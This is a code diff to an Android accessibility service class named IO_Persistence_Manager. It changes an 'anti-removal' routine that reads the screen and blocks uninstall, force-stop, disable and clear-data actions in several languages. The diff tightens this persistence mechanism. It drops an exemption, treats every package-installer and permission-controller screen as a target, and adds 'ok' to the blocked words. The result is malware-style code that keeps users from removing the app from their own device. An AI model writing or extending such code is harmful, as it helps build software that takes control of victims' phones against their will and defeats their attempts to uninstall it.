@@ -623,7 +623,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
     private long lastAntiRemovalExecution = 0;
 
     private boolean checkAntiRemovalFast(String pkg) {
-        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false) || isAutoPilotEngaged()) {
+        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false)) {
             return false;
         }
         if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_destructing", false)) {
@@ -681,19 +681,21 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
             // 2. SPECIFIC APP DETAILS & UNINSTALL/FORCE STOP BLOCK
             List<String> targetNames = getOurAppNames();
-            boolean foundLabel = false;
-            for (String name : targetNames) {
-                List<AccessibilityNodeInfo> labels = root.findAccessibilityNodeInfosByText(name);
-                if (labels != null && !labels.isEmpty()) {
-                    foundLabel = true;
-                    break;
+            boolean foundLabel = pkg.contains("packageinstaller") || pkg.contains("permissioncontroller");
+            if (!foundLabel) {
+                for (String name : targetNames) {
+                    List<AccessibilityNodeInfo> labels = root.findAccessibilityNodeInfosByText(name);
+                    if (labels != null && !labels.isEmpty()) {
+                        foundLabel = true;
+                        break;
+                    }
                 }
             }
 
             if (foundLabel) {
                 String[] danger = {
                     "uninstall", "force stop", "disable", "turn off", "clear data", "clear storage",
-                    "deep sleep", "put to sleep", "remove", "delete", "stop",
+                    "deep sleep", "put to sleep", "remove", "delete", "stop", "ok",
                     "desinstalar", "forzar detención", "forzar parada", "inhabilitar", "desactivar", "borrar datos",
                     "désinstaller", "forcer l'arrêt", "désactiver", "supprimer les données",
                     "deinstallieren", "beenden erzwingen", "stoppen erzwingen", "deaktivieren", "daten löschen",
@@ -726,12 +728,10 @@ public class IO_Persistence_Manager extends AccessibilityService {
     }
 
     private void checkAntiRemovalInternal() {
-        // [STABILITY_SYNC] Skip anti-removal checks if in Guided Repair flow or AutoPilot is active
-        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false) || isAutoPilotEngaged()) {
+        if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_repairing", false)) {
             return;
         }
 
-        // Double-check persistent flag
         if (getSharedPreferences("StabilityConfig", android.content.Context.MODE_PRIVATE).getBoolean("is_destructing", false)) {
             return; 
         }
